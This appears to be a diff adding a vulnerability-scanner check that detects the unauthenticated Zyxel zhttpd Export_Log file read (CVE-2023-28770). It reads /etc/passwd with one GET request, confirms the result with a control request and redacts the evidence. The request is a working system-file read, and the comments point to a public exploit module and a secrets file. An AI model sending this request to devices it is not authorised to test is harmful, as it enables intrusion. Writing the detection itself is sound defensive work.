@@ -1,0 +1,148 @@
+# Zyxel zhttpd Export_Log unauthenticated file read — CVE-2023-28770
+#
+# On Zyxel DX5401-B0 and other ZCFG-based CPE/router firmwares (SEC Consult
+# advisory, Dec 2022), the web server zhttpd exposes the CGI "Export_Log"
+# without authentication and treats the query string as the absolute path of
+# the file to stream back: GET /Export_Log?/etc/passwd returns /etc/passwd.
+# Fixed in V5.17(ABYO.1)C0 (DX5401-B0); several affected models are EoL.
+#
+# Detection (benign, read-only): GET /Export_Log?/etc/passwd and match the
+# file CONTENT — a passwd line with uid 0. QoD 75 (response analysis).
+#
+# Improvements over the source NASL:
+#   - The NASL matches "root:.*:0:[01]:" only. ZCFG firmwares run their admin
+#     accounts (supervisor/admin) as uid 0, so any "<name>:<pw>:0:[01]:" line
+#     is accepted.
+#   - A control request for an absent random file (its name still contains
+#     etc/passwd) must come back without a passwd line, so a blanket responder
+#     or honeypot is not reported (fail-closed: no control reply, no finding).
+#   - The NASL needs its Zyxel product detection first; this feed probes the
+#     fixed Export_Log path directly.
+#   - Account names, password hashes and gecos never reach the finding (only
+#     home:shell are kept). /data/zcfg_config.json (holds the supervisor
+#     secret, used by public exploits) is never requested.
+#
+# CVEs: the NASL lists CVE-2022-45440 (local ftpd symlink issue), CVE-2023-28769
+# (zhttpd/libclinkc.so overflows) and CVE-2023-28770 (Export_Log file read).
+# Only CVE-2023-28770 (NVD CVSS v3.1 7.5) is what this request proves; the two
+# others stay in the feed-level list for tracking/exclusion, and the finding
+# names only CVE-2023-28770.
+#
+# Ported from OpenVAS/Greenbone NVT 2022/zyxel/gb_zyxel_devices_mult_vuln_dec22_active.nasl
+# (GPL-2.0-only). Request also matches the Metasploit module
+# exploit/linux/http/zyxel_lfi_unauth_ssh_rce (Export_Log?/<path>).
+uid: 635ca24a-6511-4487-ad16-102220042596
+name: "Zyxel zhttpd Export_Log Unauthenticated File Read (CVE-2023-28770)"
+description: |
+  Tests Zyxel routers and CPEs whose zhttpd web server exposes the Export_Log
+  CGI without authentication. The feed requests /Export_Log?/etc/passwd; a
+  vulnerable device streams the file named in the query string, and a passwd
+  line with uid 0 in the reply confirms the file read. A control request for an
+  absent random file must not return a passwd file, so a server that serves the
+  same content on every request is not reported. Only the world-readable
+  /etc/passwd is read; account names, password fields and gecos are redacted
+  from the evidence.
+cves: [CVE-2023-28770, CVE-2023-28769, CVE-2022-45440]
+cvss: 7.5
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [zyxel, zhttpd, router, file-read, lfi, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://nvd.nist.gov/vuln/detail/CVE-2023-28770"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2023-28769"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2022-45440"
+  - "https://sec-consult.com/vulnerability-lab/advisory/multiple-critical-vulnerabilities-in-multiple-zyxel-devices/"
+  - "https://www.zyxel.com/global/en/support/security-advisories/zyxel-security-advisory-for-multiple-vulnerabilities"
+  - "https://www.rapid7.com/db/modules/exploit/linux/http/zyxel_lfi_unauth_ssh_rce/"
+  # OpenVAS/Greenbone NASL 2022/zyxel/gb_zyxel_devices_mult_vuln_dec22_active.nasl (GPL-2.0-only)
+
+steps:
+  # ── Pre-initialise every value read later (undefined vars abort/skip) ────
+  - id: init-passwd-r
+    action: set_var
+    var_name: passwd_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-proof
+    action: set_var
+    var_name: proof
+    var_value: ""
+
+  - id: init-ctrl-r
+    action: set_var
+    var_name: ctrl_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctrl-hit
+    action: set_var
+    var_name: ctrl_hit
+    var_value: false
+
+  # ── Read /etc/passwd through Export_Log ──────────────────────────────────
+  - id: read-passwd
+    action: http_request
+    method: GET
+    path: "/Export_Log?/etc/passwd"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: passwd_r
+
+  # No on_match: the raw body (names, hashes) must not become evidence.
+  - id: passwd-content
+    action: match
+    source: passwd_r.body
+    pattern: "(?m)^[A-Za-z0-9_.-]+:[^:\\r\\n]*:0:[01]:[^:\\r\\n]*:([^:\\r\\n]*:[^:\\r\\n]*)\\r?$"
+    condition: "passwd_r.status == 200"
+    store_as: passwd_m
+
+  - id: passwd-redact
+    action: script
+    code: |
+      if passwd_r.status == 200 && passwd_m.matched && passwd_m.captures.len() > 0 {
+        "<redacted>:<redacted>:0:0:<redacted>:" + passwd_m.captures[0]
+      } else { "" }
+    store_as: proof
+
+  # ── Control: absent random file — must NOT come back as a passwd file ────
+  - id: control
+    action: http_request
+    method: GET
+    path: "/Export_Log?/etc/passwd.noctis-absent-{{oob_token}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'proof != ""'
+    store_as: ctrl_r
+
+  - id: control-content
+    action: match
+    source: ctrl_r.body
+    pattern: "(?m)^[A-Za-z0-9_.-]+:[^:\\r\\n]*:0:[01]:"
+    condition: 'proof != ""'
+    on_match:
+      set_vars:
+        ctrl_hit: true
+
+  # ── Finding (control answered and stayed clean) ──────────────────────────
+  - id: report
+    action: match
+    source: proof
+    pattern: "^<redacted>:<redacted>:0:0:<redacted>:"
+    condition: "ctrl_r.status != 0 && ctrl_hit == false"
+    on_match:
+      finding:
+        cves: [CVE-2023-28770]
+        title: "Zyxel zhttpd Export_Log Unauthenticated File Read (CVE-2023-28770)"
+        description: "An unauthenticated GET /Export_Log?/etc/passwd returned the content of /etc/passwd (a uid 0 account line), while the same request for an absent file did not."
+        remediation: "Update the Zyxel firmware to the fixed release listed in the Zyxel security advisory (e.g. V5.17(ABYO.1)C0 for DX5401-B0), replace end-of-life models, and do not expose the device web interface to untrusted networks."
+        confidence_delta: 0.55
+        qod: 75
+        evidence: "GET /Export_Log?/etc/passwd returned /etc/passwd; control for an absent file returned no passwd content ({{proof}})"
+      stop: true
